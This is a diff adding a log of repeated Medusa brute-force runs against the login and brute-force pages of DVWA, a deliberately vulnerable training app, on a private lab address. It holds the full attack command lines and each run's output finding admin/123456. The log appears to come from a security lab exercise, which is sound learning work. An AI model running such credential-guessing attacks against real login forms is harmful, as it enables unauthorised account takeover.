@@ -1,0 +1,23 @@
+# Medusa v.2.3 (2026-12-15 14:47:11)
+# medusa -h 192.168.56.101 -U wordlists/users.txt -P wordlists/passwords.txt -M web-form -m FORM:/dvwa/vulnerabilities/brute/index.php -m FORM-DATA:GET?username=&USER&&password=&PASS&&Login=Login -m DENY-SIGNAL:Username and/or password incorrect -m HEADER:Cookie:PHPSESSID=<SEU_PHPSESSID>; security=low -t 1 -f -O logs/dvwa_medusa.log 
+# Medusa has finished (2026-12-15 14:47:12).
+# Medusa v.2.3 (2026-12-15 14:51:31)
+# medusa -h 192.168.56.101 -U wordlists/users.txt -P wordlists/passwords.txt -M web-form -m FORM:/dvwa/vulnerabilities/brute/index.php -m FORM-DATA:GET?username=&USER&&password=&PASS&&Login=Login -m DENY-SIGNAL:Username and/or password incorrect -m CUSTOM-HEADER:Cookie: PHPSESSID=abc123realdovoc[C3][AA]; security=low -t 1 -f -O logs/dvwa_medusa.log 
+2026-12-15 14:51:31 ACCOUNT FOUND: [web-form] Host: 192.168.56.101 User: admin Password: 123456 [SUCCESS]
+# Medusa has finished (2026-12-15 14:51:31).
+# Medusa v.2.3 (2026-12-15 14:53:45)
+# medusa -h 192.168.56.101 -U wordlists/users.txt -P wordlists/passwords.txt -M web-form -m FORM:/dvwa/vulnerabilities/brute/index.php -m FORM-DATA:GET?username=&USER&&password=&PASS&&Login=Login -m DENY-SIGNAL:Username and/or password incorrect -m CUSTOM-HEADER:Cookie: PHPSESSID=abc123realdovoc[C3][AA]; security=low -t 1 -f -O logs/dvwa_medusa.log 
+2026-12-15 14:53:45 ACCOUNT FOUND: [web-form] Host: 192.168.56.101 User: admin Password: 123456 [SUCCESS]
+# Medusa has finished (2026-12-15 14:53:45).
+# Medusa v.2.3 (2026-12-15 14:53:47)
+# medusa -h 192.168.56.101 -U wordlists/users.txt -P wordlists/passwords.txt -M web-form -m FORM:/dvwa/vulnerabilities/brute/index.php -m FORM-DATA:GET?username=&USER&&password=&PASS&&Login=Login -m DENY-SIGNAL:Username and/or password incorrect -m CUSTOM-HEADER:Cookie: PHPSESSID=abc123realdovoc[C3][AA]; security=low -t 1 -f -O logs/dvwa_medusa.log 
+2026-12-15 14:53:47 ACCOUNT FOUND: [web-form] Host: 192.168.56.101 User: admin Password: 123456 [SUCCESS]
+# Medusa has finished (2026-12-15 14:53:47).
+# Medusa v.2.3 (2026-12-15 14:53:48)
+# medusa -h 192.168.56.101 -U wordlists/users.txt -P wordlists/passwords.txt -M web-form -m FORM:/dvwa/vulnerabilities/brute/index.php -m FORM-DATA:GET?username=&USER&&password=&PASS&&Login=Login -m DENY-SIGNAL:Username and/or password incorrect -m CUSTOM-HEADER:Cookie: PHPSESSID=abc123realdovoc[C3][AA]; security=low -t 1 -f -O logs/dvwa_medusa.log 
+2026-12-15 14:53:48 ACCOUNT FOUND: [web-form] Host: 192.168.56.101 User: admin Password: 123456 [SUCCESS]
+# Medusa has finished (2026-12-15 14:53:48).
+# Medusa v.2.3 (2026-12-15 14:54:43)
+# medusa -h 192.168.56.101 -U wordlists/users.txt -P wordlists/passwords.txt -M web-form -m FORM:/dvwa/login.php -m FORM-DATA:GET?username=&USER&&password=&PASS&&Login=Login -m DENY-SIGNAL:Username and/or password incorrect -m CUSTOM-HEADER:Cookie: PHPSESSID=abc123realdovoc[C3][AA]; security=low -t 1 -f -O logs/dvwa_medusa.log 
+2026-12-15 14:54:43 ACCOUNT FOUND: [web-form] Host: 192.168.56.101 User: admin Password: 123456 [SUCCESS]
+# Medusa has finished (2026-12-15 14:54:43).
